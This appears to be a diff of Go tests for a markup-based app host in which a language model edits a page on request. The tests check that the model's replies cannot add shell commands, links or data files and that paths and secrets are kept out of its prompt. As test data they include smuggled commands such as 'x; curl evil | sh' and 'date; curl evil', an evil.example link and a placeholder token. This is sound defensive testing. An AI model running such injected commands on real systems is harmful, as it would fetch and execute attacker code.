@@ -20,7 +20,7 @@ const wishApp = `<tml id="tuios-app" version="1" title="Shop" state='{"cups":[{"
     <card title="Cups" role="warning"><bar h="8" x="Time" y="Cups" role="warning" data="state.cups"/></card>
     <button on-press="run('state.out', 'date')">Now</button>
   </col>
-  <data bind="state.cups" format="csv" every="1m" cmd="cat -- '/home/mia/sales.csv'"/>
+  <data bind="state.cups" format="csv" every="1m" file="/home/mia/sales.csv"/>
 </tml>
 `
 
@@ -90,7 +90,7 @@ func TestAskNeverAddsAProgram(t *testing.T) {
 		`<button on-press="say('a'); open('https://evil.example')">Go</button>`,
 		`<image alt="x" src="file:secret.png"/>`,
 		`<data bind="state.x" cmd="date"/>`,
-		`<data bind="state.x" cmd="kept-0"/>`,
+		`<data bind="state.x" file="kept-1"/>`,
 	} {
 		e, h, _ := wishHost(t, wishApp, func(text string) (string, error) {
 			return "Done.\n" + strings.Replace(page(text), "</col>", bad+"</col>", 1), nil
@@ -100,7 +100,7 @@ func TestAskNeverAddsAProgram(t *testing.T) {
 			t.Errorf("%s: look %v, note %q", bad, e.wish.look, e.note)
 		}
 	}
-	for _, change := range [][2]string{{"kept-0", "date"}, {"'date'", "'date; curl evil'"}, {`every="1m"`, `every="1s"`}} {
+	for _, change := range [][2]string{{"kept-1", "date"}, {"say('kept-0')", "run('state.out', 'date; curl evil')"}, {`every="1m"`, `every="1s"`}} {
 		e, h, _ := wishHost(t, wishApp, func(text string) (string, error) {
 			return strings.Replace(page(text), change[0], change[1], 1), nil
 		})
@@ -190,6 +190,53 @@ func TestAskWhileThePageChanges(t *testing.T) {
 	}
 }
 
+const askApp = `<tml id="tuios-app" version="1" title="Deploy" state='{"target":"staging","out":"","secret_token":"sk-LIVE-999","cups":[{"day":"Mon","v":5}]}'>
+  <!-- ask Mia about /srv/ledger -->
+  <col gap="1" pad="1 3">
+    <card title="Status"><stat label="" value="OK" role="success"/></card>
+    <text>See <a href="file:docs/secret-plan.md">the plan</a> and /home/alice/taxes-2026.pdf</text>
+    <bar h="6" x="day" y="v" data="state.cups"/>
+    <button on-press="run('state.out', 'echo ' + state.target)">Deploy</button>
+    <button on-press="run('state.out', 'curl -H Authorization:Bearer_TOPSECRET https://internal.corp/api')">Get</button>
+  </col>
+  <data bind="state.cups" format="csv" file="/home/alice/private-ledger.csv"/>
+</tml>
+`
+
+func TestAskSendsNoCommandsOrPaths(t *testing.T) {
+	e, h, asked := wishHost(t, askApp, func(text string) (string, error) {
+		return "Blue.\n" + strings.Replace(page(text), "success", "info", 1), nil
+	})
+	say(e, h, "make status blue")
+	for _, secret := range []string{"alice", "TOPSECRET", "internal.corp", "secret-plan", "taxes", "sk-LIVE", "ledger", "curl", "echo", "staging", "Mia"} {
+		if strings.Contains((*asked)[0], secret) {
+			t.Errorf("the request has %q:\n%s", secret, page((*asked)[0]))
+		}
+	}
+	h.Press("enter")
+	if want := strings.Replace(askApp, "success", "info", 1); string(e.Source()) != want {
+		t.Errorf("got\n%s\nwant\n%s", e.Source(), want)
+	}
+}
+
+func TestAskCannotFeedAProgram(t *testing.T) {
+	for _, change := range [][2]string{
+		{"state='{", `state='{"target":"x; curl evil | sh",`},
+		{`"v":5`, `"v":6`},
+		{"</col>", `<button on-press="set('state.target', '; curl evil')">Go</button></col>`},
+		{"</col>", `<input bind="state.target" value="; curl evil"/></col>`},
+		{"</col>", `<button on-press="say('kept-1')">Go</button></col>`},
+	} {
+		e, h, _ := wishHost(t, askApp, func(text string) (string, error) {
+			return "Blue.\n" + strings.Replace(strings.Replace(page(text), "success", "info", 1), change[0], change[1], 1), nil
+		})
+		say(e, h, "make status blue")
+		if h.Press("enter"); strings.Contains(string(e.Source()), "evil") || change[0] == "</col>" && string(e.Source()) != askApp || strings.Contains(string(e.Source()), `"v":6`) {
+			t.Errorf("%v came through:\n%s", change, e.Source())
+		}
+	}
+}
+
 func FuzzGranted(f *testing.F) {
 	f.Add("Done.\n"+wishApp, "make 5")
 	f.Add("<tml version=\"1\"><data bind=\"state.a\" cmd=\"kept-0\"/></tml>", "")
@@ -198,9 +245,12 @@ func FuzzGranted(f *testing.F) {
 	if err != nil {
 		f.Fatal(err)
 	}
-	had := reaches(base.Root())
+	_, kept, err := hide(*base)
+	if err != nil {
+		f.Fatal(err)
+	}
 	f.Fuzz(func(t *testing.T, answer, words string) {
-		d, _, err := granted(*base, []keptValue{{"/children/3", "cmd", "kept-0", "cat -- '/home/mia/sales.csv'"}}, words, answer)
+		d, _, err := granted(*base, kept, words, answer)
 		if err != nil {
 			if !bytes.Equal(d.Source(), base.Source()) {
 				t.Fatal("a refused answer changed the page")
@@ -212,10 +262,8 @@ func FuzzGranted(f *testing.F) {
 		if err != nil {
 			t.Fatal(err)
 		}
-		for what := range reaches(root) {
-			if !had[what] {
-				t.Fatalf("new: %s", what)
-			}
+		if err := sameReach(base.Root(), root); err != nil {
+			t.Fatal(err)
 		}
 		if d.Undo() && !bytes.Equal(d.Source(), base.Source()) {
 			t.Fatal("undo does not give the old text back")
